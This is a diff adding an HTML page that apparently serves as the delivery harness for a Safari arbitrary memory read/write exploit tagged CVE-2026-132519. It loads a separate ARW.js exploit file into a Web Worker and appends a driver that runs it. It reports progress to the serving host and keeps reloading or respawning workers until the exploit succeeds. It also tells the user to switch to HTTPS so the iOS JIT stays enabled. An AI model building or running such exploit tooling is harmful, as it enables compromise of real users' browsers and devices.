@@ -1,0 +1,87 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Safari 27.2.1 — ARW (CVE-2026-132519)</title>
+</head>
+<body>
+<pre id="out" style="font-size:11px; white-space:pre-wrap;"></pre>
+<script>
+'use strict';
+// ARW-only harness: runs ARW.js in a Worker and streams the log. 
+var out = document.getElementById('out');
+var TLM = location.origin;
+if (location.protocol === 'http:') {
+    var httpsPort = window.HTTPS_PORT || ((parseInt(location.port, 10) || 8092) + 1);
+    out.textContent = '⚠ INSECURE HTTP — iOS 26+ disables the JavaScript JIT on http pages (WebContentEnhancedSecurity), so the\n' +
+        'exploit will fail here (LANE-DIED). The page still loads, which proves\n' +
+        'you can reach the server.\n\n' +
+        'For the real test, open:  https://' + location.hostname + ':' + httpsPort + '/\n' +
+        '(accept the certificate warning once — "Show Details" → "visit website")';
+}
+function report(m) { try { fetch(TLM + '/report?ch=pc&m=' + encodeURIComponent(m), { mode: 'no-cors' }); } catch (e) {} }
+function log(m) { out.textContent += '\n' + m; report(m); }
+
+var workerBlobUrl = null, worker = null, reloadTimer = 0, lastMsg = Date.now(), attempts = 1;
+window.onerror = function (msg, src, ln, col) { log('[m] MAIN ERROR: ' + msg + ' @' + ln + ':' + col); return false; };
+
+function attachWorker() {
+    worker = new Worker(workerBlobUrl);
+    worker.onmessage = function (ev) {
+        var m = '' + ev.data;
+        lastMsg = Date.now();
+        log('[w] ' + m);
+        if (m.indexOf('LANE-DIED') === 0)
+            log('[!] JIT is disabled in this context — iOS 26+ disables JIT on insecure http pages. Use the HTTPS URL.');
+        if (/^(EXC |NO-HIT|LANE-DIED|NO-ARRAYS|IDX-FAIL|ADDROF-FAIL|\[-\] )/.test(m))
+            scheduleReload('fatal: ' + m.slice(0, 60));
+    };
+    worker.onerror = function (ev) { log('[w] worker error: ' + ev.message); };
+    lastMsg = Date.now();
+    reloadTimer = 0;
+    worker.postMessage({ start: 1, tlm: TLM });
+}
+function scheduleReload(reason) {
+    if (reloadTimer) return;
+    reloadTimer = 1;
+    log('attemping... — ' + reason);
+    try { worker.postMessage({ stop: 1 }); } catch (e) {}
+    try { worker.terminate(); } catch (e) {}
+    setTimeout(function () {
+        attempts++;
+        try { location.reload(); } catch (e) {}
+        // if the reload did nothing, respawn the worker instead (a fresh
+        // worker is a fresh JIT context)
+        setTimeout(function () {
+            log('reload didnot work — respawning worker, attempt #' + attempts);
+            attachWorker();
+        }, 4000);
+    }, 2500);
+}
+setInterval(function () {
+    if (reloadTimer) return;
+    if (Date.now() - lastMsg > 60000) scheduleReload('worker silent >60s');
+}, 3000);
+
+var cb = Date.now();
+fetch('ARW.js?cb=' + cb)
+    .then(function (r) { return r.text(); })
+    .then(function (src) {
+        // ARW.js defines no worker driver, so append a minimal one.
+        src += '\n' + [
+            'onmessage = function (e) {',
+            '    var d = e.data; if (!d || !d.start) return;',
+            '    try {',
+            "        postMessage('[*] stage 0: CVE-2026-132519 ARW bootstrap');",
+            '        var arw = runARW();',
+            "        if (arw) postMessage('[+] ARW ready — read32,write32,read64/write64 done');",
+            '    } catch (err) { postMessage(\'EXC \' + err); }',
+            '};'
+        ].join('\n');
+        workerBlobUrl = URL.createObjectURL(new Blob([src], { type: 'text/javascript' }));
+        attachWorker();
+    })
+    .catch(function (e) { log('[m] failed to load ARW.js: ' + e); });
+</script>
+</body>
+</html>
